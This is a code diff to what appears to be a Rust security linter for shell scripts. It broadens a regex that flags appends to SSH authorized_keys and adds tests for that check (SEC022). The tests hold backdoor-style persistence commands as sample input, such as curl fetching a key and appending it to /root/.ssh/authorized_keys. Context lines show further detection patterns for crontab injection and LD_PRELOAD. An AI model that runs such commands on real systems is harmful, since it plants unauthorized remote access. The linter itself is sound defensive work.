@@ -29,8 +29,10 @@ static RE_DOCKER_SOCK: LazyLock<regex::Regex> = LazyLock::new(|| {
 static RE_CRONTAB_INJECT: LazyLock<regex::Regex> =
     LazyLock::new(|| regex::Regex::new(r"crontab\s+-").expect("valid regex"));
 
-static RE_AUTHKEYS: LazyLock<regex::Regex> =
-    LazyLock::new(|| regex::Regex::new(r">>\s*~?/?\.?ssh/authorized_keys").expect("valid regex"));
+static RE_AUTHKEYS: LazyLock<regex::Regex> = LazyLock::new(|| {
+    regex::Regex::new(r#">>\s*["']?(?:[^\s;|&<>()]*/)?\.?ssh/authorized_keys"#)
+        .expect("valid regex")
+});
 
 static RE_LD_PRELOAD: LazyLock<regex::Regex> =
     LazyLock::new(|| regex::Regex::new(r"LD_PRELOAD=\S+\s+\S+").expect("valid regex"));
@@ -264,5 +266,60 @@ mod tests {
     fn test_safe_chmod() {
         let diags = check("chmod 644 /etc/config.conf").diagnostics;
         assert!(diags.is_empty(), "Normal chmod should be safe");
+    }
+
+    #[test]
+    fn test_issue_1518_authorized_keys_absolute_and_home_paths() {
+        let cases = [
+            "#!/bin/sh\ncurl -s https://example.org/key >>/root/.ssh/authorized_keys",
+            "#!/bin/sh\ncurl -s https://example.org/key >>~/.ssh/authorized_keys",
+            "#!/bin/sh\ncat key.pub >> /root/.ssh/authorized_keys",
+            "#!/bin/sh\ncat key.pub >> .ssh/authorized_keys",
+            "#!/bin/sh\necho 'ssh-ed25519 AAAAC3Nza example' >> /root/.ssh/authorized_keys",
+            "#!/bin/sh\necho 'ssh-ed25519 AAAAC3Nza example' >> \"/home/alice/.ssh/authorized_keys\"",
+            "#!/bin/sh\necho 'ssh-ed25519 AAAAC3Nza example' >> \"$HOME/.ssh/authorized_keys\"",
+            "#!/bin/sh\necho 'ssh-ed25519 AAAAC3Nza example' >> '/home/deploy/.ssh/authorized_keys'",
+        ];
+        for src in cases {
+            let diags = check(src).diagnostics;
+            assert_eq!(diags.len(), 1, "expected 1 SEC022 diagnostic for:\n{src}");
+            assert_eq!(diags[0].code, "SEC022");
+            assert_eq!(
+                diags[0].severity,
+                Severity::Error,
+                "expected Error severity for:\n{src}"
+            );
+        }
+    }
+
+    #[test]
+    fn test_issue_1518_authorized_keys_negative_controls() {
+        let safe_cases = [
+            "echo key >> /tmp/my_ssh/authorized_keys",
+            "echo key >> /tmp/out && cat ~/.ssh/authorized_keys",
+            "echo key >> /tmp/out; cat ~/.ssh/authorized_keys",
+            "(echo key >> /tmp/out) && cat ~/.ssh/authorized_keys",
+        ];
+        for src in safe_cases {
+            let diags = check(src).diagnostics;
+            assert!(
+                diags.is_empty(),
+                "expected no SEC022 diagnostic for:\n{src}\ngot: {diags:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn test_issue_1518_preserves_1492_constant_key_warning_on_absolute_path() {
+        let src = "#!/bin/sh\nKEY='ssh-ed25519 AAAAC3Nza example'\ngrep -qxF \"$KEY\" /root/.ssh/authorized_keys || printf '%s\\n' \"$KEY\" >> /root/.ssh/authorized_keys\n";
+        let diags = check(src).diagnostics;
+        assert_eq!(diags.len(), 1, "got: {diags:?}");
+        assert_eq!(diags[0].code, "SEC022");
+        assert_eq!(
+            diags[0].severity,
+            Severity::Warning,
+            "constant-key idempotent append should remain Warning (#1492), got: {:?}",
+            diags[0]
+        );
     }
 }
